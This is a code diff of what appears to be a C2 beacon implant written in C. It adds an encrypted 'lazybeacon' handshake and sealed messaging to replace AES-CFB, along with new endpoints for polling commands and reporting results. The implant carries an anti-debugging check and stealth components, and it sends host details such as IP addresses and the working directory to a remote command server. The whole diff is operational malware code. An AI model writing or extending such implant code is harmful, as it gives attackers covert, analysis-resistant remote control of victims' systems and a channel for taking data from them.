@@ -34,6 +34,7 @@
 #include "bw_slot.h"
 #include "bw_stealth.h"
 #include "cJSON.h"
+#include "lb2.h"
 
 #ifndef BSB_BUILD_NONCE
 #define BSB_BUILD_NONCE "0000000000000000"
@@ -48,6 +49,78 @@ static volatile sig_atomic_t g_stop;
 static int g_seal_enabled;
 static int g_cfg_sealed;
 static uint8_t g_cfg_nonce[8];
+
+static lb2_client_t g_lb2_client;
+static lb2_session_keys_t g_lb2_keys;
+static lb2_replay_t g_lb2_replay;
+static uint64_t g_lb2_counter = 1;
+static int g_lb2_ready = 0;
+static char g_lb2_session_id[256] = "";
+
+static int bsb_lb2_handshake(const bsb_config_t *cfg)
+{
+    char url[BSB_MAX_URL + 64];
+    char sid_buf[256] = "";
+    if (!cfg || !cfg->c2.url[0])
+        return -1;
+    if (lb2_client_init(&g_lb2_client) != 0)
+        return -1;
+    const char *hello = NULL;
+    size_t hello_len = 0;
+    if (lb2_client_hello(&g_lb2_client, &hello, &hello_len) != 0 || !hello)
+        return -1;
+    snprintf(url, sizeof(url), "%s/api/beacon/handshake", cfg->c2.url);
+    http_response_t resp = https_request_data(cfg, url, "POST", (const unsigned char *)hello, hello_len);
+    if (!resp.data || resp.len == 0)
+    {
+        free(resp.data);
+        return -1;
+    }
+    const char *val = NULL;
+    size_t vlen = 0;
+    if (lb2_json_field(resp.data, resp.len, "reply_b64", &val, &vlen) != 0 || vlen == 0 || vlen > 20000)
+    {
+        free(resp.data);
+        return -1;
+    }
+    char *reply_b64 = (char *)malloc(vlen + 1);
+    if (!reply_b64)
+    {
+        free(resp.data);
+        return -1;
+    }
+    memcpy(reply_b64, val, vlen);
+    reply_b64[vlen] = '\0';
+    val = NULL;
+    vlen = 0;
+    if (lb2_json_field(resp.data, resp.len, "session_id", &val, &vlen) != 0 || vlen == 0 || vlen >= sizeof(sid_buf))
+    {
+        free(reply_b64);
+        free(resp.data);
+        return -1;
+    }
+    memcpy(sid_buf, val, vlen);
+    sid_buf[vlen] = '\0';
+    free(resp.data);
+    int reply_len = 0;
+    unsigned char *reply = base64_decode(reply_b64, &reply_len);
+    free(reply_b64);
+    if (!reply || reply_len <= 0)
+    {
+        free(reply);
+        return -1;
+    }
+    int rc = lb2_client_finish(&g_lb2_client, (const char *)reply, (size_t)reply_len, &g_lb2_keys);
+    free(reply);
+    if (rc != 0)
+        return -1;
+    snprintf(g_lb2_session_id, sizeof(g_lb2_session_id), "%s", sid_buf);
+    bsb_set_lazybeacon_session(g_lb2_session_id);
+    lb2_replay_init(&g_lb2_replay);
+    g_lb2_counter = lb2_random_counter();
+    g_lb2_ready = 1;
+    return 0;
+}
 
 static void on_signal(int sig)
 {
@@ -161,41 +234,31 @@ static void report_result(const bsb_config_t *cfg, const char *command, const ch
         return;
     }
 
-    static uint64_t message_counter = 0;
-    message_counter++;
-    uint64_t timestamp = (uint64_t)time(NULL);
-    unsigned char iv_out[16];
-    if (!bsb_generate_secure_iv(iv_out))
+    if (!g_lb2_ready && bsb_lb2_handshake(cfg) != 0)
     {
         free(json_str);
         free(ips);
         free(pwd);
         return;
     }
-    int encrypted_len = 0;
-    unsigned char *encrypted_resp = aes256_cfb_encrypt_replay(
-        cfg->crypto.encryption_key, iv_out, (unsigned char *)json_str, strlen(json_str),
-        message_counter, timestamp, &encrypted_len);
-    if (encrypted_resp)
+    size_t json_len = strlen(json_str);
+    size_t sealed_cap = json_len + 128;
+    unsigned char *sealed = (unsigned char *)malloc(sealed_cap);
+    size_t sealed_len = 0;
+    if (!sealed || lb2_seal(&g_lb2_keys, 0, g_lb2_counter++, (const uint8_t *)json_str, json_len,
+                            NULL, 0, sealed, sealed_cap, &sealed_len) != 0)
     {
-        unsigned char *full_enc = malloc(16 + encrypted_len);
-        if (full_enc)
-        {
-            memcpy(full_enc, iv_out, 16);
-            memcpy(full_enc + 16, encrypted_resp, encrypted_len);
-            char *b64_resp = base64_encode(full_enc, 16 + encrypted_len);
-            if (b64_resp)
-            {
-                char report_url[BSB_MAX_URL + BSB_MAX_URI + 8192];
-                snprintf(report_url, sizeof(report_url), "%s%s", cfg->c2.url, cfg->c2.report_uri);
-                http_response_t resp = https_request(cfg, report_url, "POST", b64_resp);
-                free(resp.data);
-                free(b64_resp);
-            }
-            free(full_enc);
-        }
-        free(encrypted_resp);
+        free(sealed);
+        free(json_str);
+        free(ips);
+        free(pwd);
+        return;
     }
+    char report_url[BSB_MAX_URL + BSB_MAX_CLIENT_ID + 64];
+    snprintf(report_url, sizeof(report_url), "%s/api/lazybeacon/report/%s", cfg->c2.url, cfg->c2.client_id);
+    http_response_t llresp = https_request_data(cfg, report_url, "POST", sealed, sealed_len);
+    free(llresp.data);
+    free(sealed);
     free(json_str);
     free(ips);
     free(pwd);
@@ -572,33 +635,42 @@ int main(int argc, char **argv)
     char full_url[BSB_MAX_URL + BSB_MAX_URI + BSB_MAX_CLIENT_ID];
     snprintf(full_url, sizeof(full_url), "%s%s%s", cfg.c2.url, cfg.c2.uri, cfg.c2.client_id);
 
+    (void)full_url;
     while (!g_stop)
     {
         if (cfg.stealth.anti_debug && bw_traced())
             break;
-        http_response_t b64_resp = https_request(&cfg, full_url, "GET", NULL);
-        if (!b64_resp.data || b64_resp.len == 0)
+        if (!g_lb2_ready && bsb_lb2_handshake(&cfg) != 0)
         {
-            free(b64_resp.data);
             sleep_sealed(&cfg, bsb_backoff_next(&backoff));
             continue;
         }
-        int enc_len = 0;
-        unsigned char *encrypted = base64_decode(b64_resp.data, &enc_len);
-        free(b64_resp.data);
-        if (!encrypted || enc_len < 16)
+        char poll_url[BSB_MAX_URL + BSB_MAX_CLIENT_ID + 64];
+        snprintf(poll_url, sizeof(poll_url), "%s/api/lazybeacon/poll/%s", cfg.c2.url, cfg.c2.client_id);
+        http_response_t frame_resp = https_request(&cfg, poll_url, "GET", NULL);
+        if (!frame_resp.data || frame_resp.len < LB2_HEADER_BYTES + LB2_TAG_BYTES)
         {
-            free(encrypted);
+            free(frame_resp.data);
             sleep_sealed(&cfg, bsb_backoff_next(&backoff));
             continue;
         }
-        unsigned char *iv = encrypted;
-        unsigned char *ciphertext = encrypted + 16;
-        int plain_len = 0;
-        char *plaintext = (char *)aes256_cfb_decrypt(cfg.crypto.encryption_key, iv, ciphertext,
-                                                     enc_len - 16, &plain_len);
-        free(encrypted);
-        if (!plaintext || strlen(plaintext) == 0)
+        size_t plain_cap = frame_resp.len + 1;
+        char *plaintext = (char *)malloc(plain_cap);
+        size_t plain_len = 0;
+        int opened = plaintext ? lb2_open(&g_lb2_keys, 1, (const uint8_t *)frame_resp.data,
+                                          frame_resp.len, NULL, 0, &g_lb2_replay,
+                                          (uint8_t *)plaintext, plain_cap, &plain_len) : -1;
+        free(frame_resp.data);
+        if (opened != 0)
+        {
+            free(plaintext);
+            g_lb2_ready = 0;
+            bsb_set_lazybeacon_session("");
+            sleep_sealed(&cfg, bsb_backoff_next(&backoff));
+            continue;
+        }
+        plaintext[plain_len] = '\0';
+        if (plain_len == 0)
         {
             free(plaintext);
             bsb_backoff_reset(&backoff);
